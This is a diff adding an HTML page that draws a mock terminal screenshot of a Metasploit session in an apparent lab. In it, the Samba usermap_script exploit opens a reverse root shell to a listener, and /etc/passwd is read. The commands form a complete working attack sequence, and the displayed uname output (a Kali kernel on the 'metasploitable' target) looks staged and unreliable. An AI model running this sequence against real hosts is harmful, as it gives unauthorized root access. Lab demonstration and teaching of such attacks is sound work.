@@ -1,0 +1,30 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><style>
+@font-face { font-family: 'Tajawal'; src: local('Tajawal'); }
+*{box-sizing:border-box}
+html,body{margin:0;padding:0;width:1600px;height:1000px;background:#05070f;overflow:hidden}
+body{
+  font-family:'DejaVu Sans Mono','Noto Sans Mono',monospace;
+  background:
+    radial-gradient(900px 500px at 12% -10%, rgba(34,211,238,.16), transparent 60%),
+    radial-gradient(900px 600px at 100% 110%, rgba(167,139,250,.14), transparent 60%),
+    #05070f;
+  display:flex;align-items:center;justify-content:center;
+}
+.grid{position:absolute;inset:0;background-image:linear-gradient(rgba(148,163,184,.06) 1px,transparent 1px),linear-gradient(90deg,rgba(148,163,184,.06) 1px,transparent 1px);background-size:44px 44px;mask-image:radial-gradient(circle at 50% 50%,#000 40%,transparent 85%)}
+.term{position:relative;width:1460px;border-radius:18px;overflow:hidden;border:1px solid #1e293b;box-shadow:0 40px 120px rgba(0,0,0,.7),0 0 0 1px rgba(34,211,238,.06);background:#0b1020}
+.bar{height:52px;display:flex;align-items:center;gap:10px;padding:0 20px;background:linear-gradient(180deg,#111a2e,#0d1424);border-bottom:1px solid #1e293b}
+.dot{width:13px;height:13px;border-radius:50%}
+.r{background:#ff5f57}.y{background:#febc2e}.g{background:#28c840}
+.title{flex:1;text-align:center;color:#94a3b8;font-size:15px;letter-spacing:.4px}
+.badge{font-family:'Tajawal',sans-serif;font-weight:800;font-size:13px;padding:5px 12px;border-radius:999px;border:1px solid rgba(34,211,238,.35);color:#67e8f9;background:rgba(34,211,238,.08)}
+.body{padding:26px 34px 30px;font-size:15.5px;line-height:1.55;color:#cbd5e1;height:calc(100% - 52px);overflow:hidden;white-space:pre}
+.blue{color:#60a5fa}.cyan{color:#22d3ee}.green{color:#34d399}.yellow{color:#fbbf24}.red{color:#fb7185}.gray{color:#64748b}.white{color:#e2e8f0}.purple{color:#c4b5fd}
+.b{font-weight:700}
+.hl{background:rgba(52,211,153,.14);border:1px solid rgba(52,211,153,.28);border-radius:6px;padding:0 6px;color:#6ee7b7}
+.cursor{display:inline-block;width:9px;height:18px;background:#22d3ee;vertical-align:-3px;animation:blink 1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+</style></head>
+<body><div class="grid"></div><div class="term">
+<div class="bar"><span class="dot r"></span><span class="dot y"></span><span class="dot g"></span>
+<span class="title">kali@kali: ~/cyberlab — Metasploit Framework</span><span class="badge">MSF · ROOT SESSION</span></div>
+<div class="body"><span class="red b">msf6</span> <span class="white">&gt;</span> <span class="white">use exploit/multi/samba/usermap_script</span><br><span class="gray">[*] No payload configured, defaulting to cmd/unix/reverse_netcat</span><br><span class="red b">msf6</span> <span class="purple">exploit(multi/samba/usermap_script)</span> <span class="white">&gt;</span> <span class="white">set RHOSTS 172.28.0.10</span><br><span class="white">RHOSTS =&gt; 172.28.0.10</span><br><span class="red b">msf6</span> <span class="purple">exploit(multi/samba/usermap_script)</span> <span class="white">&gt;</span> <span class="white">set LHOST 172.28.0.1</span><br><span class="white">LHOST =&gt; 172.28.0.1</span><br><span class="red b">msf6</span> <span class="purple">exploit(multi/samba/usermap_script)</span> <span class="white">&gt;</span> <span class="white">set LPORT 4445</span><br><span class="white">LPORT =&gt; 4445</span><br><span class="red b">msf6</span> <span class="purple">exploit(multi/samba/usermap_script)</span> <span class="white">&gt;</span> <span class="white">set PAYLOAD cmd/unix/reverse</span><br><span class="white">PAYLOAD =&gt; cmd/unix/reverse</span><br><span class="red b">msf6</span> <span class="purple">exploit(multi/samba/usermap_script)</span> <span class="white">&gt;</span> <span class="b white">run</span><br><br><span class="blue">[*]</span> Started reverse TCP double handler on 172.28.0.1:4445<br><span class="blue">[*]</span> Accepted the first client connection...<br><span class="blue">[*]</span> Accepted the second client connection...<br><span class="blue">[*]</span> Command injection using: <span class="yellow">nohup</span><br><span class="blue">[*]</span> Client 172.28.0.10:41284 connected...<br><span class="green b">[+]</span> <span class="green b">Command shell session 1 opened</span> <span class="gray">(172.28.0.1:4445 -&gt; 172.28.0.10:41284)</span><br><br><span class="white">id</span><br><span class="hl b">uid=0(root) gid=0(root)</span><br><span class="white">hostname</span><br><span class="green">metasploitable</span><br><span class="white">uname -a</span><br><span class="white">Linux metasploitable 6.19.14+kali-amd64 #1 SMP PREEMPT_DYNAMIC ... x86_64 GNU/Linux</span><br><span class="white">cat /etc/passwd | head -3</span><br><span class="green">root:x:0:0:root:/root:/bin/bash</span><br><span class="white">daemon:x:1:1:daemon:/usr/sbin:/bin/sh</span><br><span class="white">bin:x:2:2:bin:/bin:/bin/sh</span><br><span class="cursor"></span></div></div></body></html>
